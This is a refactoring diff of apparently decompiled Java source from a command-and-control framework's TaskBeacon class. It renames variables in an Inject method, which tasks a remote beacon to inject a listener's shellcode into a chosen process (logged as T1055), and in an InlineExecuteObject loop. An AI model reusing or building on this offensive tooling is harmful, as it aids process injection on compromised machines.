@@ -627,25 +627,25 @@ public class TaskBeacon {
         }
     }
 
-    public void Inject(String var1, int var2, String var3, String var4) {
-        AssertUtils.TestPID(var2);
-        AssertUtils.TestSetValue(var4, "x86, x64");
-        ScListener var5 = ListenerUtils.getListener(this.client, var3);
+    public void Inject(String var1, int pid, String var3, String arch) {
+        AssertUtils.TestPID(pid);
+        AssertUtils.TestSetValue(arch, "x86, x64");
+        ScListener scListener = ListenerUtils.getListener(this.client, var3);
         String var6 = "Inject";
         DevLog.log(DevLog.STORY.CS0215_TEST_EXPORTLOCAL, this.getClass(), var6, "002");
-        byte[] var7 = var5.exportLocal(this.client, var1, var4, 1);
-        String var8 = this.checkProcessInjectExplicitHook(var1, var7, var2, 0, var4);
+        byte[] var7 = scListener.exportLocal(this.client, var1, arch, 1);
+        String var8 = this.checkProcessInjectExplicitHook(var1, var7, pid, 0, arch);
         if (CommonUtils.isNullOrEmpty(var8)) {
-            this.builder.setCommand(var4.equals("x64") ? 43 : 9);
-            this.builder.addInteger(var2);
+            this.builder.setCommand(arch.equals("x64") ? 43 : 9);
+            this.builder.addInteger(pid);
             this.builder.addInteger(0);
             this.builder.addString(CommonUtils.bString(var7));
             byte[] var9 = this.builder.build();
             this.conn.call("beacons.task", CommonUtils.args(var1, var9));
         }
 
-        this.log_task(var1, "Tasked beacon to inject " + var5 + " into " + var2 + " (" + var4 + ")", "T1055");
-        this.linkToPayloadLocal(var5);
+        this.log_task(var1, "Tasked beacon to inject " + scListener + " into " + pid + " (" + arch + ")", "T1055");
+        this.linkToPayloadLocal(scListener);
     }
 
     public void Inject(int var1, String var2, String var3) {
@@ -658,9 +658,9 @@ public class TaskBeacon {
 
     public void InlineExecuteObject(String var1, String var2) {
         for (String bid : this.bids) {
-            BeaconEntry var4 = DataUtils.getBeacon(this.data, bid);
-            if (var4 != null) {
-                this.InlineExecuteObject(bid, var1, var2, var4.arch());
+            BeaconEntry beaconEntry = DataUtils.getBeacon(this.data, bid);
+            if (beaconEntry != null) {
+                this.InlineExecuteObject(bid, var1, var2, beaconEntry.arch());
             }
         }
     }
